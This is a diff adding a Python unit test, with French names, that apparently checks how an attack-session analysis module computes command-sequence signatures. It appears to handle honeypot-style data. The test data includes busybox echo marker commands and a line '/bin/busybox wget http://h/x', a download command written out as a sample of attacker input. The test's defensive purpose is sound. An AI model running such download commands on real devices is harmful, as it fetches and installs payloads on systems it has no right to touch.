@@ -368,3 +368,10 @@ def test_attaques_validees_et_agregees():
     assert banc_auto.attaques_valides(ok * 11) is None
     b = banc_auto.agreger([{"t": "a", "attaques": ok}, {"t": "b", "attaques": ok + [ok[0] | {"port": 80, "flux": 5}]}])
     assert b["attaques"][0] == ok[0] | {"flux": 80} and b["attaques"][1]["port"] == 80
+
+
+def test_signature_ignore_les_marqueurs_aleatoires():
+    a = [{"commande": "enable"}, {"commande": "/bin/busybox echo -e '\\x46\\x44\\x50\\x54'"}]
+    b = [{"commande": "enable"}, {"commande": "/bin/busybox echo -e '\\x57\\x4a\\x5a\\x59'"}]
+    c = [{"commande": "enable"}, {"commande": "/bin/busybox wget http://h/x"}]
+    assert banc_auto.signature(a) == banc_auto.signature(b) != banc_auto.signature(c)
